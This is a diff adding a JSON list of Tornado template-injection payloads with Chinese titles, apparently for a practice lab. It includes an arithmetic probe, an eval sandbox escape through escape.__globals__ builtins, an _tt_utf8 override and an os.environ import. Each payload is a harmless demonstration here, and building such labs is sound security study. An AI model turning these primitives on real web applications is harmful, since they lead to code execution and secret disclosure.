@@ -1,0 +1,38 @@
+[
+  {
+    "title": "算术探测 {{ }}",
+    "text": "{{7*7}}"
+  },
+  {
+    "title": "escape → __builtins__ → eval（示意，勿对生产环境使用）",
+    "text": "{{ escape.__globals__['__builtins__']['eval']('7*7') }}"
+  },
+  {
+    "title": "指令备忘：{% raw expr %}（单表达式，不做 autoescape）",
+    "text": "{% raw '<b>x</b>' %}"
+  },
+  {
+    "title": "apply / end（与内部过滤器配合时的语法面）",
+    "text": "{% apply escape %}{{ '<x>' }}{% end %}"
+  },
+  {
+    "title": "劫持 _tt_utf8（类型/编码相关技巧，见剪存与 lamaper）",
+    "text": "{% set _tt_utf8 = str %}{{ 'demo' }}"
+  },
+  {
+    "title": "import / from（需合法模块路径）",
+    "text": "{% from os import environ %}{{ environ is not None }}"
+  },
+  {
+    "title": "handler.get_argument（本靶场桩 → Flask request）",
+    "text": "{{ handler.get_argument('q', 'default') }}"
+  },
+  {
+    "title": "datetime 等默认命名空间键",
+    "text": "{{ datetime is not None }}"
+  },
+  {
+    "title": "json_encode / linkify / squeeze（默认注入函数名）",
+    "text": "{{ json_encode({'a': 1}) }}"
+  }
+]
